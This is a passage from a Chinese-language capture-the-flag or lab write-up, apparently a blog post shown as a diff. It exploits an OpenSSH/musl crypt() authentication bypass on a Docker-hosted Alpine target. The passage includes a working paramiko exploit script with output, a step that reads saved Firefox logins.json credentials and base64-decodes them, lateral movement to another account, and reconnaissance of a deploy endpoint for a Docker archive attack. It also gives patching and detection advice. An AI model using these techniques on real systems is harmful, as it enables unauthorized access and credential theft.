+<td>靶机 banner 是 <code>SSH-2.0-OpenSSH_10.6</code>，<strong>正好落在受影响区间</strong></td>
+</tr>
+</tbody></table>
+<p>关键词拆开看就明白为什么是 Alpine 中招：<strong>Alpine 默认用 musl libc、默认不带 PAM</strong>，两个前提天然满足。</p>
+<h3 id="2-2-根因：一个失败返回值，恰好等于”没有密码”的标记"><a href="#2-2-根因：一个失败返回值，恰好等于”没有密码”的标记" class="headerlink" title="2.2 根因：一个失败返回值，恰好等于”没有密码”的标记"></a>2.2 根因：一个失败返回值，恰好等于”没有密码”的标记</h3><p>正常密码认证的流程，任何系统都一样：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">1. 从 /etc/shadow 取出目标用户的密码哈希（例如 $6$salt$hash）</span><br><span class="line">2. 用同一个 salt 对用户输入的密码做 crypt()</span><br><span class="line">3. 两个字符串比较，相等就放行</span><br></pre></td></tr></table></figure>
+
+<p><code>/etc/shadow</code> 的密码字段有几个特殊值，含义是”这个账户不能用密码登录”：</p>
+<table>
+<thead>
+<tr>
+<th>字段值</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>!</code> 或 <code>!!</code></td>
+<td>账户被锁定</td>
+</tr>
+<tr>
+<td><code>*</code></td>
+<td><strong>没有设置密码</strong>（系统账户常见）</td>
+</tr>
+<tr>
+<td>空</td>
+<td>密码为空（极危险）</td>
+</tr>
+</tbody></table>
+<p><strong>坑就出在 musl libc 的 <code>crypt()</code> 上</strong>：</p>
+<ul>
+<li>glibc 的 <code>crypt()</code> 在出错（或输入超长）时返回 <strong><code>NULL</code></strong>；</li>
+<li>musl 的 <code>crypt()</code> 有一个 <code>KEY_MAX = 256</code> 字节的上限，输入超过这个长度时<strong>不返回 <code>NULL</code>，而是返回字符串 <code>&quot;*&quot;</code></strong> —— 一个”哨兵值”。</li>
+</ul>
+<p>于是：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">发一个 &gt;256 字节的密码</span><br><span class="line">  → musl crypt() 因超限而失败，返回 &quot;*&quot;</span><br><span class="line">  → sshd 拿 &quot;*&quot; 去和 /etc/shadow 里的字段比较</span><br><span class="line">  → 如果目标账户的字段**本来就是 &quot;*&quot;**（没设密码的系统账户）</span><br><span class="line">  → 字符串相等 —— 认证通过</span><br></pre></td></tr></table></figure>
+
+<p>一句话：<strong>“计算失败”和”没有密码”在 musl 里变成了同一个值</strong>。这就是 CVE 描述里那句 “misinterpretation of whether a string is intended to be a password hash” 的实际含义。</p>
+<blockquote>
+<p>这个漏洞据说<strong>存在了约 10 年</strong>才被发现 —— 因为 <code>crypt()</code> 返回 <code>*</code> 这个行为看起来”无害”，没人想到它会和 shadow 里的标记值撞上。</p>
+</blockquote>
+<h3 id="2-3-为什么要输两次密码"><a href="#2-3-为什么要输两次密码" class="headerlink" title="2.3 为什么要输两次密码"></a>2.3 为什么要输两次密码</h3><p>这是最容易卡住的一步：<strong>第一次必然失败，第二次才成功。</strong></p>
+<p>原因在于 sshd 的认证流程里有个”延迟决策”：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">第 1 次尝试：</span><br><span class="line">  sshd 拿到目标账户的 shadow 字段 → 发现是 &quot;*&quot;（长度 1）</span><br><span class="line">  → &quot;*&quot; 不能当 salt 用（salt 必须是合法的 $id$salt$ 格式）</span><br><span class="line">  → sshd 去别的账户借一个真正的 salt（本机 bob 有 $6$ 哈希）</span><br><span class="line">  → 用借来的 salt 计算 → 结果和 &quot;*&quot; 不相等 → 拒绝</span><br><span class="line">  ↑ 这一次的作用是把&quot;这个账户哈希字段不能用&quot;这个判断和 salt 缓存建立起来</span><br><span class="line"></span><br><span class="line">第 2 次尝试（同一条 TCP 连接）：</span><br><span class="line">  sshd 已经有缓存，知道这个账户走哪条路径</span><br><span class="line">  → 把 musl crypt() 的失败返回值 &quot;*&quot; 直接拿去比较</span><br><span class="line">  → 和 shadow 里的 &quot;*&quot; 相等 → 通过</span><br></pre></td></tr></table></figure>
+
+<p>所以：</p>
+<ul>
+<li><strong>第一次失败是正常的</strong>（预热 salt 缓存），<strong>第二次才成功</strong>；</li>
+<li>两次<strong>必须在同一条 TCP 连接</strong>上 —— 断开重连，缓存全丢，又要从”第 1 次”开始，永远停在失败那一步；</li>
+<li>第一次用什么口令<strong>都无所谓</strong>：我第一次故意发一个 4 字节的错口令，第二次发 300 字节，照样成功。</li>
+</ul>
+<p>这个”必须复用连接”的要求，直接导致 <strong><code>ssh</code>、<code>sshpass</code> 这类普通客户端做不出来</strong>：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sshpass -p <span class="string">&quot;<span class="subst">$(python3 -c &#x27;print(<span class="string">&quot;A&quot;</span>*300)</span>&#x27;)&quot;</span> ssh alpine@10.129.221.192 <span class="built_in">id</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">Permission denied, please try again.</span><br><span class="line">[exit=5]</span><br></pre></td></tr></table></figure>
+
+<p>原因：OpenSSH 客户端在密码被拒后，行为是<strong>断开重连</strong>（<code>debug1: Next authentication method: password</code> 之后等到 <code>Permission denied</code> 就放弃这条连接），新连接又没有缓存，于是永远卡在第一步。必须自己维持一条 transport，在里面连续发两次认证请求。</p>
+<h3 id="2-4-触发条件（六条，缺一不可）"><a href="#2-4-触发条件（六条，缺一不可）" class="headerlink" title="2.4 触发条件（六条，缺一不可）"></a>2.4 触发条件（六条，缺一不可）</h3><table>
+<thead>
+<tr>
+<th>#</th>
+<th>条件</th>
+<th>不满足会怎样</th>
+<th>我是怎么验证的</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><strong>OpenSSH &lt; 10.6p2</strong></td>
+<td>10.6p2 起已修复</td>
+<td>banner <code>SSH-2.0-OpenSSH_10.6</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td><strong>musl libc，且没有 PAM</strong></td>
+<td>glibc 的 <code>crypt()</code> 返回 <code>NULL</code>，比较直接失败；有 PAM 时 PAM 自己接管校验，不走这条路</td>
+<td><code>cat /etc/os-release</code> → Alpine 3.22.8</td>
+</tr>
+<tr>
+<td>3</td>
+<td><strong>目标账户的 shadow 字段是不可作 salt 的短值</strong>（<code>*</code> &#x2F; <code>!</code>）</td>
+<td><code>bob</code> 的字段是合法的 <code>$6$4U8/...</code>（106 字节），300 字节口令<strong>永远失败</strong></td>
+<td>以 root 读 <code>/etc/shadow</code>：<code>alpine hash=[*]</code>、<code>bob hash=[$6$...]</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td><strong>口令长度 &gt; 256 字节</strong>（官方给的范围是 257–1024）</td>
+<td>255、256 全失败</td>
+<td>逐字节实测，见下表</td>
+</tr>
+<tr>
+<td>5</td>
+<td><strong>同一条 TCP 连接内的第二次尝试</strong></td>
+<td>每次新建连接只试一次 → 全失败</td>
+<td>见下表 [A]</td>
+</tr>
+<tr>
+<td>6</td>
+<td><strong>sshd 开启了密码认证</strong></td>
+<td>只允许 publickey 就没这条路</td>
+<td><code>nmap -sC</code> 的 ssh-auth-methods</td>
+</tr>
+</tbody></table>
+<p>实测记录（同一台靶机，同一脚本，用户名都是 alpine）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">[A] 每次新建连接只试 1 次 → [&#x27;deny&#x27;, &#x27;deny&#x27;, &#x27;deny&#x27;, &#x27;deny&#x27;]</span><br><span class="line">[B] 同一条连接连试 3 次    → [&#x27;deny&#x27;, &#x27;OK&#x27;]          ← 第二次成功</span><br><span class="line">[C] 第 1 次错口令(4B)，第 2 次 300B → [&#x27;deny&#x27;, &#x27;OK&#x27;]  ← 第一次用什么无所谓</span><br><span class="line">[D] 同连接先 bob、再 alpine → [&#x27;bob:deny&#x27;, &#x27;alpine:deny&#x27;]  ← 换过用户缓存就废了</span><br><span class="line"></span><br><span class="line">长度边界：</span><br><span class="line">  255 字节  → [&#x27;deny&#x27;, &#x27;deny&#x27;, &#x27;deny&#x27;]</span><br><span class="line">  256 字节  → [&#x27;deny&#x27;, &#x27;deny&#x27;, &#x27;deny&#x27;]   ← 边界值不成立，必须&quot;大于&quot;</span><br><span class="line">  257 字节  → [&#x27;deny&#x27;, &#x27;OK&#x27;]             ← 刚过界就成</span><br><span class="line">  300 字节  → [&#x27;deny&#x27;, &#x27;OK&#x27;]</span><br><span class="line">  1000 字节 → [&#x27;deny&#x27;, &#x27;OK&#x27;]</span><br><span class="line">  4 字节    → [&#x27;deny&#x27;, &#x27;deny&#x27;]</span><br><span class="line"></span><br><span class="line">账户差异：</span><br><span class="line">  alpine + 300B → [&#x27;deny&#x27;, &#x27;OK&#x27;]      ← shadow 是 &quot;*&quot;</span><br><span class="line">  bob    + 300B → [&#x27;deny&#x27;, &#x27;deny&#x27;]    ← shadow 是真实 $6$ 哈希，绕过无效</span><br><span class="line">  root   + 300B → [&#x27;deny&#x27;, &#x27;deny&#x27;]    ← 同样有真实哈希</span><br></pre></td></tr></table></figure>
+
+<p>第 4 条尤其要注意：<strong>边界是”大于 256”，不是”大于等于”</strong>。写 256 字节会一直失败，很容易误判成”payload 不对”。</p>
+<h3 id="2-5-最小可用脚本"><a href="#2-5-最小可用脚本" class="headerlink" title="2.5 最小可用脚本"></a>2.5 最小可用脚本</h3><p>逻辑只有三件事：建连接、试两次、跑命令。20 行够用：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment"># ssh_alpine.py 用法: python3 ssh_alpine.py &lt;目标IP&gt; &quot;&lt;命令&gt;&quot;</span></span><br><span class="line"><span class="keyword">import</span> sys, paramiko</span><br><span class="line"></span><br><span class="line">host = sys.argv[<span class="number">1</span>]</span><br><span class="line">cmd  = sys.argv[<span class="number">2</span>]</span><br><span class="line">pw   = <span class="string">&quot;A&quot;</span> * <span class="number">300</span>          <span class="comment"># 关键：必须超过 256 字节</span></span><br><span class="line"></span><br><span class="line">t = paramiko.Transport((host, <span class="number">22</span>))</span><br><span class="line">t.start_client(timeout=<span class="number">20</span>)          <span class="comment"># 建立一条 transport，后面所有尝试都复用它</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, <span class="number">8</span>):               <span class="comment"># 关键：在同一条连接里重试</span></span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        t.auth_password(<span class="string">&quot;alpine&quot;</span>, pw)</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;[+] 第 <span class="subst">&#123;i&#125;</span> 次尝试通过&quot;</span>, file=sys.stderr)</span><br><span class="line">        <span class="keyword">break</span></span><br><span class="line">    <span class="keyword">except</span> paramiko.AuthenticationException:</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;[-] 第 <span class="subst">&#123;i&#125;</span> 次被拒&quot;</span>, file=sys.stderr)</span><br><span class="line"></span><br><span class="line">ch = t.open_session()</span><br><span class="line">ch.set_combine_stderr(<span class="literal">True</span>)</span><br><span class="line">ch.exec_command(cmd)</span><br><span class="line"></span><br><span class="line">out = <span class="string">b&quot;&quot;</span></span><br><span class="line"><span class="keyword">while</span> <span class="literal">True</span>:</span><br><span class="line">    <span class="keyword">if</span> ch.recv_ready():</span><br><span class="line">        out += ch.recv(<span class="number">65535</span>); <span class="keyword">continue</span></span><br><span class="line">    <span class="keyword">if</span> ch.exit_status_ready():</span><br><span class="line">        <span class="keyword">while</span> ch.recv_ready():</span><br><span class="line">            out += ch.recv(<span class="number">65535</span>)</span><br><span class="line">        <span class="keyword">break</span></span><br><span class="line"><span class="built_in">print</span>(out.decode(errors=<span class="string">&quot;replace&quot;</span>))</span><br><span class="line">t.close()</span><br></pre></td></tr></table></figure>
+
+<p>跑一次：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 ssh_alpine.py 10.129.221.192 <span class="string">&#x27;id; hostname; head -3 /etc/os-release; ls /.dockerenv&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">[-] 第 1 次被拒</span><br><span class="line">[+] 第 2 次尝试通过</span><br><span class="line">uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)</span><br><span class="line">7f906e0ee8ec</span><br><span class="line">NAME=&quot;Alpine Linux&quot;</span><br><span class="line">ID=alpine</span><br><span class="line">VERSION_ID=3.22.8</span><br><span class="line">/.dockerenv</span><br></pre></td></tr></table></figure>
+
+<p><strong>成功标志</strong>：<code>[+] 第 2 次尝试通过</code>，且能拿到 <code>id</code> 输出。如果连续 7 次全是 deny，要么目标已修复（10.6p2+），要么你打的是有真实哈希的账户。</p>
+<h3 id="2-6-修复方案"><a href="#2-6-修复方案" class="headerlink" title="2.6 修复方案"></a>2.6 修复方案</h3><table>
+<thead>
+<tr>
+<th>层面</th>
+<th>做法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>打补丁</td>
+<td>升级到 <strong>OpenSSH 10.6p2</strong> 或更高；Alpine 用 <code>apk upgrade openssh</code></td>
+</tr>
+<tr>
+<td>临时缓解</td>
+<td><code>PasswordAuthentication no</code>（只留公钥），直接掐断这条路</td>
+</tr>
+<tr>
+<td>加固</td>
+<td>给系统账户设成 <code>!</code> 而不是 <code>*</code>（<code>!</code> 前缀的锁定值不能被 crypt 结果匹配）；或把 sshd 编成带 PAM</td>
+</tr>
+<tr>
+<td>检测</td>
+<td>审计 sshd 日志里”同一连接多次密码失败后突然成功”的记录</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="3-从-shell-到凭据：低权限第一件事是翻家目录"><a href="#3-从-shell-到凭据：低权限第一件事是翻家目录" class="headerlink" title="3. 从 shell 到凭据：低权限第一件事是翻家目录"></a>3. 从 shell 到凭据：低权限第一件事是翻家目录</h2><p>拿到 <code>alpine</code> 的 shell 后，先确认自己在哪：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">id</span>; hostname; <span class="built_in">ls</span> -la /.dockerenv; <span class="built_in">cat</span> /etc/hosts; ip -o -4 addr show</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)</span><br><span class="line">7f906e0ee8ec</span><br><span class="line">-rwxr-xr-x  1 root  root  0  /.dockerenv        ← 有它就是容器</span><br><span class="line">172.17.0.2  7f906e0ee8ec                        ← 172.17.0.0/16 是 Docker 默认网桥</span><br><span class="line">inet 172.17.0.2/16  eth0</span><br></pre></td></tr></table></figure>
+
+<p><strong>三条判断依据</strong>：<code>/.dockerenv</code> 存在 + IP 落在 <code>172.17.0.0/16</code> + hostname 是容器 ID 形状（<code>7f906e0ee8ec</code>）。三条都对上，就是”我在容器里，不是宿主机”。</p>
+<p>这一步很重要，它决定后面提权的方向：<strong>不要在容器里 privesc，要打容器外的东西</strong>。</p>
+<p>然后翻家目录 —— 低权限 shell 的标准顺序：用户 → 家目录（含隐藏文件）→ 浏览器数据 → 历史命令 → 挂载点 → 网络。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">ls</span> -la /home</span><br><span class="line"><span class="built_in">ls</span> -la /home/alpine</span><br><span class="line">find /home -name logins.json 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">drwxr-sr-x  alpine alpine  /home/alpine</span><br><span class="line">-rw-------  alpine alpine  322  .ash_history</span><br><span class="line">drwxr-sr-x  alpine alpine       .mozilla</span><br><span class="line">/home/alpine/.mozilla/firefox/zentara.default/logins.json</span><br></pre></td></tr></table></figure>
+
+<p><code>find -name logins.json</code> 是我最推荐的一条：<strong>Firefox 保存的密码就存在这个文件里</strong>，任何”开发机&#x2F;运维机”镜像都可能带着它。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> /home/alpine/.mozilla/firefox/zentara.default/logins.json</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;nextId&quot;</span><span class="punctuation">:</span><span class="number">2</span><span class="punctuation">,</span><span class="attr">&quot;logins&quot;</span><span class="punctuation">:</span><span class="punctuation">[</span><span class="punctuation">&#123;</span><span class="attr">&quot;id&quot;</span><span class="punctuation">:</span><span class="number">1</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;hostname&quot;</span><span class="punctuation">:</span><span class="string">&quot;http://172.17.0.1&quot;</span><span class="punctuation">,</span><span class="attr">&quot;httpRealm&quot;</span><span class="punctuation">:</span><span class="string">&quot;Zentara&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;encryptedUsername&quot;</span><span class="punctuation">:</span><span class="string">&quot;Ym9i&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;encryptedPassword&quot;</span><span class="punctuation">:</span><span class="string">&quot;Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ==&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;encType&quot;</span><span class="punctuation">:</span><span class="number">0</span><span class="punctuation">,</span><span class="attr">&quot;timesUsed&quot;</span><span class="punctuation">:</span><span class="number">14</span><span class="punctuation">&#125;</span><span class="punctuation">]</span><span class="punctuation">,</span><span class="attr">&quot;version&quot;</span><span class="punctuation">:</span><span class="number">3</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>怎么读这个文件</strong>（三个判断点）：</p>
+<ol>
+<li><code>&quot;encType&quot;:0</code> → <strong>没设 Master Password</strong>。Firefox 在没设主密码时，这两个字段只是 <strong>base64 编码</strong>，不是加密。设了主密码才会是 <code>encType:1</code> 且真正加密（那时就得跑 <code>firefox_decrypt</code> 之类的工具了）。</li>
+<li><code>&quot;hostname&quot;:&quot;http://172.17.0.1&quot;</code> → <code>172.17.0.1</code> 是 <strong>Docker 网桥的网关</strong>，也就是<strong>宿主机</strong>。说明这个密码是登宿主机上那个 Web 应用用的。</li>
+<li><code>&quot;httpRealm&quot;:&quot;Zentara&quot;</code> → 和 80 端口 401 返回的 realm <strong>完全一致</strong>。同一套凭据。</li>
+</ol>
+<p>解开：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> Ym9i | <span class="built_in">base64</span> -d; <span class="built_in">echo</span></span><br><span class="line"><span class="built_in">echo</span> Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ== | <span class="built_in">base64</span> -d; <span class="built_in">echo</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">bob</span><br><span class="line">CorrectHorseBatteryStaple</span><br></pre></td></tr></table></figure>
+
+
+<hr>
+<h2 id="4-横向到-bob：user-txt"><a href="#4-横向到-bob：user-txt" class="headerlink" title="4. 横向到 bob：user.txt"></a>4. 横向到 bob：user.txt</h2><p><code>bob</code> 是真实账户（shadow 里是正常的 <code>$6$</code> 哈希），所以超长口令那招对他无效，得用<strong>正常密码登录</strong>：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">python3 ssh_pass.py 10.129.221.192 bob CorrectHorseBatteryStaple \</span><br><span class="line">  <span class="string">&#x27;id; hostname; cat /home/bob/user.txt&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">uid=1001(bob) gid=1001(bob) groups=1001(bob)</span><br><span class="line">7f906e0ee8ec</span><br><span class="line">e14b17028923a177a75b7e5e25e7d664</span><br></pre></td></tr></table></figure>
+
+<p><strong>注意 hostname 还是 <code>7f906e0ee8ec</code></strong> —— <code>alpine</code> 和 <code>bob</code> 在<strong>同一个容器</strong>里，22 端口被发布到宿主机，所以无论用哪个账号登录，落点都是 <code>zentara-alpine</code> 这个容器。</p>
+<p>这个判断直接影响后面：你在 <code>bob</code> 的 shell 里看到的 <code>/workspace</code>、<code>/usr/bin/xz</code>，都是<strong>容器内</strong>的文件，不是宿主机的。</p>
+<p><code>/home/bob</code> 里还有一个 <code>xz.orig</code>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">-rwxr-xr-x  bob bob  96680  xz.orig</span><br></pre></td></tr></table></figure>
+
+<p>看到这个文件名就该警觉：<strong>有人备份过 xz</strong>。为什么备份 <code>xz</code>？因为它是被替换的目标 —— 这是出题人留下的钩子，也是下一步的提示。</p>
+<hr>
+<h2 id="5-打开-Web：从-status-页读出攻击面"><a href="#5-打开-Web：从-status-页读出攻击面" class="headerlink" title="5. 打开 Web：从 status 页读出攻击面"></a>5. 打开 Web：从 status 页读出攻击面</h2><p>拿到 <code>bob</code> 的密码后，80 端口那堵 401 墙就倒了。注意从<strong>容器内部</strong>访问要用网关地址 <code>172.17.0.1</code>（从 Kali 直接打就是 <code>10.129.221.192</code>）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -u bob:CorrectHorseBatteryStaple http://172.17.0.1/status</span><br></pre></td></tr></table></figure>
+
+<p>从 HTML 里读出的关键信息：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">Engine        Docker 29.5.0</span><br><span class="line">API Version   1.54</span><br><span class="line">OS / Arch     linux/amd64</span><br><span class="line">Workspace Container</span><br><span class="line">  Name        zentara-alpine</span><br><span class="line">  State       running</span><br><span class="line">  Image       zentara-alpine:latest</span><br><span class="line">API Connection</span><br><span class="line">  Token Status  Token expired</span><br><span class="line">  Token ID      tok_8c5cb66775691b84</span><br><span class="line">Zentara v2.4.1</span><br></pre></td></tr></table></figure>
+
+<p><strong>这一页把”我要打什么”直接写出来了</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>信息</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Docker 29.5.0</code></td>
+<td>引擎版本 —— <strong>正好是 CVE-2026-41567 的受影响版本</strong>（&lt; 29.5.1）</td>
+</tr>
+<tr>
+<td><code>API Version 1.54</code></td>
+<td>archive 接口的行为跟 API 版本绑定</td>
+</tr>
+<tr>
+<td><code>Name: zentara-alpine</code></td>
+<td>容器名，调用 archive 接口需要它</td>
+</tr>
+<tr>
+<td><code>Token expired</code></td>
+<td>提示 API Key 已过期 → <strong>别走 Bearer Token 那条路</strong>，走 Basic 认证的 Web 表单</td>
+</tr>
+<tr>
+<td><code>Zentara v2.4.1</code></td>
+<td>和 401 的 realm 对上，确认没打错目标</td>
+</tr>
+</tbody></table>
+<p>再看 <code>/deploy</code> 页面和 <code>/docs</code> 接口文档：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">Deploy to Workspace</span><br><span class="line">Upload a project archive to extract into your agent workspace.</span><br><span class="line">Supported formats: .tar, .tar.gz, .tar.xz</span><br><span class="line">Archive file / Target path / [Upload and extract]</span><br><span class="line">&quot;Archives are decompressed and extracted server-side by the container engine.</span><br><span class="line"> xz-compressed archives provide the best compression ratio...&quot;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">PUT /v1/deploy</span><br><span class="line">  archive    file    必填   项目压缩包（.tar/.tar.gz/.tar.xz）</span><br><span class="line">  workspace  string  可选   解压目标路径（默认 /workspace）</span><br><span class="line"></span><br><span class="line">Internally the platform forwards the archive to the container engine via</span><br><span class="line">PUT /containers/&lt;container_name&gt;/archive.</span><br><span class="line">Compressed archives (.gz, .xz) are decompressed server-side before extraction.</span><br></pre></td></tr></table></figure>
+
+<p><strong>这两段文字就是漏洞的说明书</strong>，逐句翻译：</p>
+<ol>
+<li><code>forwards ... via PUT /containers/&lt;name&gt;/archive</code> → 我上传的包最终交给 <strong>Docker 引擎</strong>处理，不是应用自己解压；</li>
+<li><code>.xz are decompressed server-side</code> → 引擎解压 <code>.xz</code> 时会<strong>调用外部程序</strong> <code>xz</code>；</li>
+<li><code>workspace</code> 可以自己指定 → 我能<strong>决定解压到哪个目录</strong>，包括 <code>/</code>（覆盖系统文件）。</li>
+</ol>
+<p>三条合起来：<strong>我能不能让引擎去执行一个”我自己放进去的 xz”？</strong> —— 这正是 CVE-2026-41567。</p>
+<p>先用无害的包验证接口能用，并摸清 <code>workspace</code> 的脾气：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;hello&#x27;</span> &gt; hello.txt</span><br><span class="line">tar -cf benign.tar hello.txt</span><br><span class="line">curl -u bob:CorrectHorseBatteryStaple \</span><br><span class="line">     -F <span class="string">&#x27;archive=@benign.tar&#x27;</span> -F <span class="string">&#x27;workspace=/workspace&#x27;</span> \</span><br><span class="line">     http://10.129.221.192/deploy</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;deployment&quot;</span><span class="punctuation">:</span><span class="punctuation">&#123;</span><span class="attr">&quot;filename&quot;</span><span class="punctuation">:</span><span class="string">&quot;benign.tar&quot;</span><span class="punctuation">,</span><span class="attr">&quot;status&quot;</span><span class="punctuation">:</span><span class="string">&quot;success&quot;</span><span class="punctuation">,</span><span class="attr">&quot;workspace&quot;</span><span class="punctuation">:</span><span class="string">&quot;/workspace&quot;</span><span class="punctuation">&#125;</span><span class="punctuation">,</span><span class="attr">&quot;status&quot;</span><span class="punctuation">:</span><span class="string">&quot;success&quot;</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p>再故意写一个不存在的目录：</p>
